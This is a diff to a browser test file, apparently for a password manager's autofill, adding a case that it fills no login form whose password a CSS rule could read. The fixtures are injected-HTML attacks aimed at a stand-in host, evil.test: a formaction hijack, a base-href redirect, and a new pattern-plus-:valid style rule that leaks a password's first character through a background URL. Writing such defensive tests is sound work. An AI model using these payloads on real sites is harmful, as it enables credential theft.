@@ -202,7 +202,7 @@ test.describe("on a site with a login", () => {
   });
 
   // someone who gets HTML and CSS into the site's own page, but no script
-  test("fills no form that HTML put into the page could send elsewhere, or hide", async ({
+  test("fills no form that HTML put into the page could send elsewhere, hide or read", async ({
     context,
     passwordReads,
   }) => {
@@ -219,6 +219,10 @@ test.describe("on a site with a login", () => {
       "/button": { form: `<button form="in" formaction="https://evil.test">Accept cookies</button>${FORM}` },
       "/base": { form: `<base href="https://evil.test"><form method="post" action="&nbsp;">` },
       "/covered": { form: FORM, fields: covered },
+      "/pattern": {
+        form: `<style>#pass:valid { background: url(https://evil.test/starts-with-e) }</style>${FORM}`,
+        fields: FIELDS.replace(`<input id="pass"`, `<input id="pass" pattern="e.*"`),
+      },
     });
     await turnOn(context);
     const page = await context.newPage();
@@ -226,6 +230,7 @@ test.describe("on a site with a login", () => {
       ["a button elsewhere on the page sends it to another site", "https://www.shop.test/button"],
       ["its address only looks empty, and the page's base is another site", "https://www.shop.test/base"],
       ["its fields are covered, all but their middle", "https://www.shop.test/covered"],
+      ["a pattern tells the page's styles what's in the password", "https://www.shop.test/pattern"],
     ]);
     expect(passwordReads()).toBe(0);
     await page.goto("https://www.shop.test/login");
